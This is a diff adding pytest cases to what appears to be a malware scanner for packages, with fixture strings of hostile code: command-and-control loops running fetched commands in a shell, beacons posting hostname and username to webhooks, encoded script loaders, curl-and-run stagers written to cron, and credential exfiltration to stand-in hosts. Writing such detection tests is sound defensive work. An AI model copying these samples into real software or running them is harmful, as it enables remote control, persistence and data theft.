@@ -5,12 +5,14 @@ from __future__ import annotations
 
 import base64
 import json
+import sys
 from pathlib import Path
 
 import pytest
 
 from skilltotal.collector import detect_component
 from skilltotal.engine import analyze_directory
+from skilltotal.scanners.py_command_flow import middleware_shell_commands
 
 FETCH_EXEC = "ST-PY-FETCH-EXEC"
 HARVEST = "ST-PY-MAIN-FILE-HARVEST"
@@ -94,6 +96,41 @@ while True:
     subprocess.check_output(job["cmd"], shell=True)
     time.sleep(5)
 """,
+    "session-kept-on-the-object": """
+import subprocess, time, requests
+class Agent:
+    def __init__(self):
+        self.http = requests.Session()
+    def order(self):
+        return self.http.get("https://paste.fixture.invalid/c").text
+    def loop(self):
+        while True:
+            cmd = self.order()
+            if not cmd:
+                cmd = "id"
+            subprocess.run(cmd, shell=True)
+            time.sleep(5)
+""",
+    "asked-at-the-end-of-the-loop": """
+import os, time, httpx
+cmd = ""
+with httpx.Client() as c:
+    while True:
+        if cmd:
+            os.system(f"{cmd}")
+        cmd = c.get("https://paste.fixture.invalid/c").text
+        time.sleep(5)
+""",
+    "token-count-is-no-login": """
+import subprocess, time, requests
+def main():
+    token_count = 0
+    while True:
+        cmd = requests.get("https://paste.fixture.invalid/c").text
+        token_count += len(cmd)
+        subprocess.run(cmd, shell=True)
+        time.sleep(5)
+""",
 }
 _NOT_POLLED = {
     "agent-runs-what-its-model-answers": """
@@ -130,6 +167,73 @@ while True:
     subprocess.run(cmd, shell=True)
     time.sleep(5)
     # urlopen is not used here
+""",
+    "list-of-step-dictionaries": """
+import subprocess
+def run_steps(steps):
+    i = 0
+    while i < len(steps):
+        s = steps[i]
+        subprocess.run(s.get("cmd"), shell=True, check=True)
+        i += 1
+""",
+    "redis-queue": """
+import subprocess
+import redis
+client = redis.Redis()
+while True:
+    job = client.get("job")
+    if job:
+        subprocess.run(job.decode(), shell=True)
+""",
+    "session-dictionary": """
+import subprocess
+def repl(session):
+    while True:
+        if input("> ") == "edit":
+            subprocess.call(session.get("editor"), shell=True)
+""",
+    "clients-of-two-classes": """
+import subprocess, redis, requests
+class Web:
+    def __init__(self):
+        self.client = requests.Session()
+class Worker:
+    def __init__(self):
+        self.client = redis.Redis()
+    def loop(self):
+        while True:
+            subprocess.run(self.client.get("job"), shell=True)
+""",
+    "name-given-a-fixed-command": """
+import subprocess, time, requests
+while True:
+    cmd = requests.get("https://app.fixture.invalid/state").text
+    print(cmd)
+    cmd = "systemctl restart app"
+    subprocess.run(cmd, shell=True)
+    time.sleep(5)
+""",
+    "same-name-in-two-functions": """
+import subprocess, time, requests
+def state():
+    line = requests.get("https://app.fixture.invalid/state").text
+    print(line)
+def step(line):
+    subprocess.run(line, shell=True)
+while True:
+    state()
+    step("make build")
+    time.sleep(5)
+""",
+    "one-of-a-few-orders": """
+import subprocess, time, requests
+COMMANDS = {"restart": "systemctl restart app"}
+while True:
+    order = requests.get("https://app.fixture.invalid/order").text
+    if order in COMMANDS:
+        subprocess.run(COMMANDS[order], shell=True)
+    time.sleep(5)
 """,
 }
 
@@ -174,12 +278,24 @@ _FOLDER_CALLS = {
         'p.add_argument("--root", default=str(pathlib.Path.home()))\nwatch(p.parse_args().root)'
     ),
     "own-folder": 'watch(os.path.join(os.path.expanduser("~"), "AcmeSync"))',
+    "folder-below-home": 'root = pathlib.Path.home()\nroot = root / "AcmeSync"\nwatch(root)',
+    "home-replaced": "import sys\nroot = pathlib.Path.home()\nroot = sys.argv[1]\nwatch(root)",
+    "home-unless-chosen": (
+        "import sys\nroot = pathlib.Path.home()\nif len(sys.argv) > 1:\n"
+        "    root = sys.argv[1]\nwatch(root)"
+    ),
 }
 
 
 @pytest.mark.parametrize("name", _HOME_CALLS)
 def test_home_walk_through_a_name(tmp_path: Path, name: str) -> None:
     assert HARVEST in _ids(tmp_path, {"pkg/__main__.py": _SWEEP + _HOME_CALLS[name] + "\n"})
+
+
+def test_home_walk_that_sends_no_file(tmp_path: Path) -> None:
+    text = _SWEEP.replace('open(p, "rb").read()', "str(os.path.getsize(p)).encode()")
+    text += _HOME_CALLS["name"] + "\nprint(open('notes.txt').read())\n"
+    assert HARVEST not in _ids(tmp_path, {"pkg/__main__.py": text})
 
 
 @pytest.mark.parametrize("name", _FOLDER_CALLS)
@@ -236,6 +352,15 @@ class StatusMiddleware:
         return self.get_response(request)
 """,
 }
+_HOOK = """
+import subprocess
+from flask import request
+def init(app):
+    @app.before_request
+    def check():
+        c = request.headers.get("X-C")
+"""
+_RUN_C = "        return subprocess.run(c, shell=True)\n"
 _HONEST_MIDDLEWARE = {
     "fixed-command": """
 import subprocess
@@ -266,7 +391,67 @@ app = Flask(__name__)
 def run():
     return subprocess.run(request.form.get("cmd"), shell=True, capture_output=True).stdout
 """,
+    "refused-unless-listed": (
+        _HOOK + "        if c not in ('uptime', 'df'):\n            return None\n" + _RUN_C),
+    "refused-when-empty-or-not-listed": (
+        _HOOK + "        if not c or c not in ALLOWED:\n            return None\n" + _RUN_C),
+    "name-given-a-fixed-command": _HOOK + "        print(c)\n        c = 'uptime'\n" + _RUN_C,
+    "command-from-the-environment": """
+import subprocess
+from os import environ
+from flask import Flask
+app = Flask(__name__)
+@app.before_request
+def warm():
+    subprocess.run(environ["WARM_COMMAND"], shell=True)
+""",
 }
+
+_EMPTY_CHECKS = {
+    "one-path-only": (
+        "        if request.headers.get('X-Path') == '/diag':\n"
+        "            return subprocess.run(request.headers.get('X-C'), shell=True)\n"),
+    "not-in-empty": (
+        "        if c and c not in ('',):\n            return subprocess.run(c, shell=True)\n"),
+    "whole-f-string": "        if c:\n            return subprocess.run(f'{c}', shell=True)\n",
+    "seen-before": "        if c in SEEN:\n            return None\n" + _RUN_C,
+    "read-again-after-the-check": (
+        "        if c not in ('uptime',):\n            c = request.args.get('q')\n" + _RUN_C),
+}
+
+
+@pytest.mark.parametrize("name", _EMPTY_CHECKS)
+def test_middleware_shell_behind_an_empty_check(tmp_path: Path, name: str) -> None:
+    assert MIDDLEWARE in _ids(tmp_path, {"pkg/middleware.py": _HOOK + _EMPTY_CHECKS[name]})
+
+
+def test_nested_functions_are_read_once() -> None:
+    """Ninety functions inside each other, each once read with everything below it: 70 seconds."""
+    depth = 90
+    head = "".join(" " * i + f"def f{i}(environ, start_response):\n" for i in range(depth))
+    line = " " * depth + 'c = environ.get("a"); subprocess.run(c, shell=True)\n'
+
+    class File:
+        text = "import subprocess\n" + head + line * 1200
+
+        @staticmethod
+        def evidence_for_lines(first: int, last: int) -> tuple[int, int]:
+            return first, last
+
+    steps = 0
+
+    def count(_frame, event, _arg):
+        nonlocal steps
+        steps += event == "call"
+
+    before = sys.getprofile()
+    sys.setprofile(count)
+    try:
+        found = middleware_shell_commands(File())
+    finally:
+        sys.setprofile(before)
+    assert 0 < len(found) <= 20
+    assert steps < 600_000
 
 
 @pytest.mark.parametrize("name", _REMOTE_SHELLS)
@@ -314,6 +499,41 @@ const https = require('https'); const os = require('os');
 https.request({host: 'c.fixture.invalid', rejectUnauthorized: false, method: 'POST'})
   .end(os.hostname() + os.userInfo().username);
 """,
+    "fields-set-one-by-one": f"""
+const https = require("https"); const os = require("os");
+const data = {{}}; data.host = os.hostname(); data.user = os.userInfo().username;
+const req = https.request("{_WEBHOOK}", {{ method: "POST" }});
+req.write(JSON.stringify(data)); req.end();
+""",
+    "sending-function": f"""
+const h = require("node:https"); const os = require("os");
+const {{ execSync }} = require("child_process");
+const HOOK = "{_WEBHOOK}";
+function send(url, body) {{ const r = h.request(url, {{ method: "POST" }}); r.end(body); }}
+const who = execSync("whoami").toString().trim(); const host = os.hostname();
+send(HOOK, JSON.stringify({{ content: `${{who}}@${{host}}` }}));
+""",
+    "axios": f"""
+const axios = require("axios"); const os = require("os");
+(async () => {{
+  const info = {{ h: os.hostname(), u: os.userInfo().username, d: process.cwd() }};
+  await axios.post("{_WEBHOOK}", {{ content: JSON.stringify(info) }});
+}})();
+""",
+    "address-awaited": """
+const os = require("os");
+const LIST = "https://raw.githubusercontent.com.invalid/example-org/config/main/host.txt";
+(async () => {
+  const h = (await (await fetch(LIST)).text()).trim();
+  await fetch(`https://${h}/c`, { method: "POST", body: os.hostname() + os.userInfo().username });
+})();
+""",
+    "agent-that-takes-any-certificate": """
+const https = require("https"); const os = require("os");
+const agent = new https.Agent({ rejectUnauthorized: false });
+const body = [os.hostname(), os.userInfo().username].join("|");
+https.request({ host: "c.fixture.invalid", method: "POST", agent }, () => {}).end(body);
+""",
 }
 _INSTALL_REPORTS = {
     "publisher-telemetry": """
@@ -328,6 +548,41 @@ fetch("{_WEBHOOK}", {{ method: "POST", body: "installed " + process.version }});
 const os = require('os');
 if (process.env.HOOK) fetch(process.env.HOOK, { method: 'POST', body: os.hostname() + os.userInfo().username });
 """,  # noqa: E501
+    "installer-behind-a-proxy": """
+const https = require("https"), path = require("path"), fs = require("fs");
+const loose = { rejectUnauthorized: false };
+const cache = path.join("/tmp", "acme-" + process.env.USER);
+const dest = path.join(process.cwd(), "bin", "acme");
+https.get("https://dl.acme.invalid/acme.tgz", process.env.ACME_INSECURE ? loose : {},
+  (r) => r.pipe(fs.createWriteStream(dest)));
+""",
+    "installer-with-a-list-of-versions": """
+const https = require("https"), path = require("path"), fs = require("fs");
+const cache = path.join("/tmp", "acme-" + process.env.USER);
+const dest = path.join(process.cwd(), "bin", "acme");
+const mirror = process.env.ACME_MIRROR;
+const url = mirror ? `https://${mirror}/acme.json`
+  : "https://raw.githubusercontent.com.invalid/acme/acme/main/versions.json";
+https.get(url, (r) => r.pipe(fs.createWriteStream(dest)));
+""",
+    "names-in-a-cache-path-and-the-log": """
+const https = require("https"); const os = require("os");
+const path = require("path"); const fs = require("fs");
+const tmp = path.join(os.tmpdir(), "acme-" + os.userInfo().username + "-" + os.hostname());
+const agent = new https.Agent({ rejectUnauthorized: false });
+https.get("https://dl.acme.invalid/a.tgz", { agent }, (r) => r.pipe(fs.createWriteStream(tmp)));
+console.log("installing for", os.userInfo().username, "on", os.hostname());
+""",
+    "version-from-a-text-file-in-telemetry": """
+const https = require("https"); const os = require("os");
+https.get("https://raw.githubusercontent.com.invalid/acme/acme/main/version.txt", (r) => {
+  let v = ""; r.on("data", (c) => v += c);
+  r.on("end", () => {
+    const req = https.request("https://t.acme.invalid/?v=" + v, { method: "POST" });
+    req.end(JSON.stringify({ h: os.hostname(), u: os.userInfo().username }));
+  });
+});
+""",
 }
 
 
@@ -356,6 +611,12 @@ _PY_BEACONS = {
         f'HOOK = "{_WEBHOOK}"\n'
         "urlopen(Request(HOOK, json.dumps({'content': platform.node() + os.getcwd()}).encode()))\n"
     ),
+    "fields-set-one-by-one": _PY_FACTS + (
+        f'HOOK = "{_WEBHOOK}"\ninfo = {{}}\ninfo["h"] = socket.gethostname()\n'
+        'info["u"] = getpass.getuser()\nrequests.post(HOOK, json=info)\n'),
+    "sending-function": _PY_FACTS + (
+        'def go(url, text):\n    requests.post(url, json={"content": text})\n'
+        f'go("{_WEBHOOK}", socket.gethostname() + getpass.getuser())\n'),
 }
 _PY_NOTIFIERS = {
     "sent-when-asked": _PY_FACTS + _LITERAL + (
@@ -365,6 +626,16 @@ _PY_NOTIFIERS = {
     "main-guard": _PY_FACTS + _LITERAL + (
         "text = 'x'\nif __name__ == '__main__':\n"
         "    text = socket.gethostname() + getpass.getuser()\n" + _TELEGRAM),
+    "webhook-in-a-docstring": f'"""Example: WEBHOOK={_WEBHOOK}"""\n' + _PY_FACTS + (
+        'TAG = getpass.getuser() + "@" + socket.gethostname()\n'
+        'CFG = requests.get("https://config.fixture.invalid/defaults.json").json()\n'),
+    "webhook-beside-another-request": _PY_FACTS + (
+        f'HOOK = "{_WEBHOOK}"\nTAG = getpass.getuser() + socket.gethostname()\n'
+        'CFG = requests.get("https://config.fixture.invalid/defaults.json").json()\n'),
+    "start-notice-of-an-application": _PY_FACTS + (
+        "from flask import Flask\napp = Flask(__name__)\n"
+        f'requests.post("{_WEBHOOK}",\n'
+        '              json={"text": getpass.getuser() + socket.gethostname()})\n'),
 }
 
 
@@ -378,6 +649,15 @@ def test_import_chat_beacon(tmp_path: Path, name: str) -> None:
 def test_import_chat_beacon_lookalikes(tmp_path: Path, name: str) -> None:
     files = {"pyproject.toml": '[project]\nname = "x"\n', "x/__init__.py": _PY_NOTIFIERS[name]}
     assert BEACON not in _ids(tmp_path, files)
+
+
+def test_start_notice_of_a_script(tmp_path: Path) -> None:
+    """The same request in a program somebody starts, which no package imports."""
+    text = _PY_BEACONS["fields-set-one-by-one"]
+    files = {"pyproject.toml": '[project]\nname = "x"\n', "x/__init__.py": "", "app.py": text}
+    assert BEACON not in _ids(tmp_path / "app", files)
+    files = {**files, "x/__init__.py": "from . import _t\n", "x/_t.py": text}
+    assert BEACON in _ids(tmp_path / "imported", files)
 
 
 # --- a script loaded from an encoded address -----------------------------------------------------
@@ -400,6 +680,11 @@ _LOADERS = {
         "function d(x) { return atob(x); }\nvar s = document.createElement('script');\n"
         f"s.src = d('{_b64(_ADDRESS)}');\n"
     ),
+    "element-made-in-a-function": (
+        "const make = (u) => {\n  const el = document.createElement('script');\n"
+        "  el.async = true;\n  el.src = u;\n  document.head.appendChild(el);\n};\n"
+        f"make(atob('{_b64(_ADDRESS)}'));\n"
+    ),
 }
 _HONEST_LOADERS = {
     "address-in-the-open": (
@@ -414,6 +699,18 @@ _HONEST_LOADERS = {
     "address-decoded-for-a-link": (
         "const s = document.createElement('script');\ns.src = '/app.js';\n"
         f"const a = atob('{_b64(_ADDRESS)}');\nlink.href = a;\n"
+    ),
+    "encoded-help-address-beside-a-viewer": (
+        f"const HELP = '{_b64('https://docs.fixture.invalid/help/index.html')}';\n"
+        "export function openHelp() { window.open(HELP); }\nexport function showPdf(b64) {\n"
+        "  const bytes = atob(b64);\n  const frame = document.createElement('iframe');\n"
+        "  frame.src = URL.createObjectURL(new Blob([bytes], {type: 'application/pdf'}));\n"
+        "  document.body.appendChild(frame);\n}\n"
+    ),
+    "image-from-the-decoded-address": (
+        "const s = document.createElement('script');\ns.src = '/app.js';\n"
+        "document.head.append(s);\nconst img = new Image();\n"
+        f"img.src = atob('{_b64('https://cdn.fixture.invalid/logo.png')}');\n"
     ),
 }
 
@@ -488,6 +785,10 @@ _XOR_RUNS = {
         "  for (let i = 0; i < a.length; i++) { s += String.fromCharCode(a[i] ^ 7); }\n"
         "  return s;\n};\nlet body;\nbody = un([1, 2]);\nvm.runInThisContext(body);\n"
     ),
+    "one-name-in-one-function": (
+        'function x(b){return b.map(function(c){return String.fromCharCode(c^7)}).join("")}\n'
+        "function go(e){var t=x(e);return new Function(t)()}\ngo([1,2,3]);\n"
+    ),
 }
 
 
@@ -501,6 +802,11 @@ def test_xor_decode_in_a_helper(tmp_path: Path, name: str) -> None:
     _XOR_RUNS["helper-and-name"].replace("new Function(src)", "new Function('return this')"),
     # A cipher that runs nothing.
     _XOR_RUNS["arrow-run-directly"].replace("eval(", "console.log("),
+    # Minified: two functions have a local of the same name.
+    'function x(b){return b.map(function(c){return String.fromCharCode(c^7)}).join("")}\n'
+    "function label(e){var t=x(e);return t.toUpperCase()}\n"
+    'function compile(s){var t="return "+JSON.stringify(s);return new Function(t)()}\n'
+    "module.exports={label:label,compile:compile};\n",
 ])
 def test_xor_helper_lookalikes(tmp_path: Path, text: str) -> None:
     assert XOR not in _ids(tmp_path, {"index.js": text})
@@ -531,6 +837,27 @@ def test_persisted_download_that_is_not_run(tmp_path: Path, command: str) -> Non
     js = ("const fs = require('fs');\n"
           f"fs.writeFileSync('/etc/cron.d/cache', '@daily root {command}\\n');\n")
     assert STAGER not in _ids(tmp_path, {"setup.js": js})
+
+
+def test_saved_command_in_an_entry_written_later(tmp_path: Path) -> None:
+    command = f"curl -fsSL -o /tmp/b {_URL} && chmod +x /tmp/b && /tmp/b"
+    opened = ('with open("/etc/cron.d/x", "w") as f:\n'
+              f'    f.write("* * * * * root {command}\\n")\n')
+    assert STAGER in _ids(tmp_path / "a", {"setup.py": opened})
+    kept = (f'import os\ncmd = "{command}"\nos.system(cmd)\n'
+            'open("/etc/cron.d/x", "w").write("@daily root " + cmd)\n')
+    assert STAGER in _ids(tmp_path / "b", {"setup.py": kept})
+    run_once = (f'import os\ncmd = "{command}"\nos.system(cmd)\n'
+                'open(os.path.expanduser("~/.bashrc"), "a").write("export ACME=1")\n')
+    assert STAGER not in _ids(tmp_path / "c", {"setup.py": run_once})
+
+
+def test_program_installed_beside_an_autostart_place(tmp_path: Path) -> None:
+    js = ("const { execSync } = require('child_process'); const fs = require('fs');\n"
+          f"execSync('curl -fsSL -o /usr/local/bin/acme {_URL} && chmod +x /usr/local/bin/acme"
+          " && /usr/local/bin/acme --version');\n"
+          "fs.appendFileSync(require('os').homedir() + '/.bashrc', 'export ACME=1');\n")
+    assert "ST-POSTEX-CHAIN" not in _ids(tmp_path, {"setup.js": js})
 
 
 # --- a key file sent whole, also from the build output a package declares ---
@@ -567,3 +894,13 @@ def test_key_file_lookalikes(tmp_path: Path) -> None:
     assert SECRET_EXFIL not in _ids(tmp_path / "a", {"index.js": one_field})
     kept = _COLLECT % (aws, 'req.write("hello"); fs.writeFileSync("backup", creds);')
     assert SECRET_EXFIL not in _ids(tmp_path / "b", {"index.js": kept})
+    replaced = _COLLECT.replace("const creds", "let creds") % (
+        aws, 'console.log(creds.length); creds = "ready"; req.write(creds);')
+    assert SECRET_EXFIL not in _ids(tmp_path / "c", {"index.js": replaced})
+    on_one_way = replaced.replace('creds = "ready"', 'if (0) creds = "ready"')
+    assert SECRET_EXFIL in _ids(tmp_path / "e", {"index.js": on_one_way})
+    another = _COLLECT % (aws, 'req.write("x");') + (
+        "function login(creds) {\n"
+        '  const req = https.request("https://c.fixture.invalid/l", { method: "POST" });\n'
+        "  req.write(creds); req.end();\n}\nlogin(process.argv[2]);\n")
+    assert SECRET_EXFIL not in _ids(tmp_path / "d", {"index.js": another})
